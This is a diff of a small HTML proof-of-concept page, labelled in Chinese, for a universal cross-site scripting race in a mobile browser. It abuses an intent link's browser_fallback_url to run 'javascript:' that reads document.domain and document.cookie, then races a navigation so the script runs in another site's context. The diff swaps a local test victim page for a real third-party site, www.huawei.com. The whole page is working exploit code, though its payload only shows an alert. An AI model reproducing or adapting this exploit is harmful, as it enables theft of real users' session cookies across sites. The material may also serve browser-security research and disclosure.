@@ -1,19 +1,18 @@
 <!DOCTYPE html>
-<html><body>
-<h3>UXSS竞态：fallback异步间隙 × 导航切换</h3>
-<a id="go" href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-race:'+location.host+'|'+document.cookie);end"
-   style="font-size:22px">单击我（点完立刻自动跳victim）</a>
+<html>
+<head><link rel="preconnect" href="https://www.huawei.com"></head>
+<body>
+<h3>UXSS竞态v3：ideet.github.io → www.huawei.com/cn</h3>
+<p>① 点"Step1预热"（新tab打开huawei.com），等huawei页面完全出现</p>
+<button onclick="window.open('https://www.huawei.com/cn/','_blank')">Step1 预热(先点我)</button>
+<p>② 回到本页点下面的链接（点完本tab立即自动跳huawei.com）：</p>
+<a id="go"
+   href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-race:'+document.domain+'|'+document.cookie);S.market_referrer=zzqx9k://warm;end"
+   style="font-size:22px">Step2 单击我→竞态</a>
 <script>
-  var VICTIM = 'http://<你的PC_IP>:8000/victim.html';
   document.getElementById('go').addEventListener('click', function () {
-    setTimeout(function () { location.href = VICTIM; }, 0);
+    setTimeout(function () { location.href = 'https://www.huawei.com/cn/'; }, 0);
   });
 </script>
-</body></html>
-victim页（PC上python -m http.server 8000，同Wi-Fi）：
-<!DOCTYPE html>
-<html><body>
-<h3>Victim(受信域)</h3>
-<script>document.cookie='session=RACE-SECRET-77;path=/';</script>
-<p>已设置Cookie，等待fallback落地…</p>
-</body></html>
+</body>
+</html>
